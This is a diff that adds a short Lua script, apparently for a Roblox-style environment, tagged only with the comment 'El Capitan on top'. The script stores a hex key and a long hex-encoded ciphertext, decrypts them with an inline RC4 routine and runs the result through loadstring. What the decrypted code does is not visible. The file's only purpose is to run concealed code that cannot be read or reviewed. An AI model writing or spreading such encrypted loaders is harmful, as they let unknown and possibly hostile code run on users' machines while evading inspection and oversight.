@@ -1,0 +1,33 @@
+--[[ ⚓ El Capitan on top ]]
+local k="42bad6604123d52b7ef431f0c8402b83a54397e40ae4dfa0c11e64213f39aefb"
+local d="ea4b5a4c33f823d164c415bfa9bf37218c04e3c5e39ffaf442f9ee46965ae1dd372bd731dcad063c918bb55e939a3382ce9112b16ee791c96dd3938f5090bb0b4055adc24bed8bd83541f37f3c4bc018b3d85bf3b17067382cdd1383ca6464a68a3cd1540d3a37328c9371d1a70023082a0d1dc4265498b55bd6527549e365fa8058deeecde5fc9cce5826fdf79a11eaf36267c3a7ae755c14d2edc99060fe7658816857d6386e3357e73e54ed569e43303126963bcaaba2926f9b1aba858d79c8ce7b02ec4580346e49da945fe158e37434a378bcbedcf18fe3d91088f6ffc443bd68e37da56fa431a0da66f4812aa1dbda67607454b539a47fccb25a13017640eb131d27478acdc0a12b2711f643d841d332726b7d85cdf1a243df2066012951aa7f0f7d470afec8a63a2c61df46d9958720c66efab59f95a9055a12a24451d404315100c3a1a8bfb88da1a714d9c81470296f3aeb149d7f3e60c9ac65ea7628ce89ec6fa048db41b25a59e5bcdcb7945004b2b562ac91901911d79018b5594042ba9d71db796db51f82b7b1d5704812c3c4631dbd54d2861ee9a57b7f49eb13895196879b9647df91c87fa569ac529707f444ee490d990330dcd79e6bbaa8c9f7dd4a0c5e0e61010092b0fa1f598ca2917905ee277981cada29fa101e427c9bdc7bddc429fc7b95a2696a65929992ef8998f00ee70468497be29821bcb9d29e9996992dd9fb5302a72dee84077ddb0e52b3ca9fe0887d2a714df2b322e22ee5720bb6f91068cb5793e3d73067001f0ae23e29c1eb6f6325526414e1dc93c60842ac6ad768922b3648afbbc9263c5cb4aab795ae21867110ae2b5140bc796bc0b056b9fe1671845ab661fdb0c4e239176423566f29d530667d1bd1b680cf61109cf58a820d42a182bbb91538943394"
+local function hx(s)
+  local r={}
+  for i=1,#s,2 do r[#r+1]=tonumber(s:sub(i,i+1),16) end
+  return r
+end
+local function rc4(key,data)
+  local S={}
+  for i=0,255 do S[i]=i end
+  local j=0
+  for i=0,255 do
+    j=(j+S[i]+key[i%#key+1])%256
+    S[i],S[j]=S[j],S[i]
+  end
+  local out={}
+  local i,j=0,0
+  for n=1,#data do
+    i=(i+1)%256
+    j=(j+S[i])%256
+    S[i],S[j]=S[j],S[i]
+    local t=(S[i]+S[j])%256
+    out[n]=string.char(bit32.bxor(data[n],S[t]))
+  end
+  return table.concat(out)
+end
+local kb=hx(k)
+local db=hx(d)
+local src=rc4(kb,db)
+local fn,err=loadstring(src)
+if not fn then error(err) end
+fn()
